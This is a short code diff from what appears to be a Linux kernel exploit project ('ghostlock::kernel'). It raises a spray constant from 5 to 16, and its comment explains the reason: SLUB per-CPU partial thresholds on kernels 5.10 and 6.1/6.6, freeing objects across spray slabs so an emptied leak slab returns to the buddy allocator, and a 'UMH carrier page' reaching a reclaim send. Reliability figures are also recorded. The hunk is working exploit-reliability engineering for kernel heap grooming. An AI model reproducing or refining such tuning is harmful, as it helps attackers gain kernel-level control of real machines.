@@ -20,7 +20,14 @@ namespace ghostlock::kernel {
      * slab_order.h); these constants stay the default and the tcp payload's
      * requirement. */
     inline constexpr unsigned MM_ORDER = 3;
-    inline constexpr unsigned MM_PARTIALS = 5;
+    /* Must exceed the mm cache's per-CPU partial drain threshold: cpu_partial
+     * is 13 objects on 5.10 (2 slabs on 6.1/6.6). prepare_ctxs() frees one
+     * object in each of (1 + MM_PARTIALS) spray slabs, and the chain only
+     * drains after enough full->partial freezes; below the threshold the
+     * emptied leak slab stays frozen on the per-CPU list and is never
+     * discarded to the buddy, so the UMH carrier page never reaches the
+     * reclaim send (diting 5.10.236: 5 misses, 16 delivers). */
+    inline constexpr unsigned MM_PARTIALS = 16;
 
     inline constexpr unsigned long ORDER3_SIZE = PAGE_SIZE << MM_ORDER;
     inline constexpr unsigned long SKB_SEND_SIZE = ORDER3_SIZE * 2;
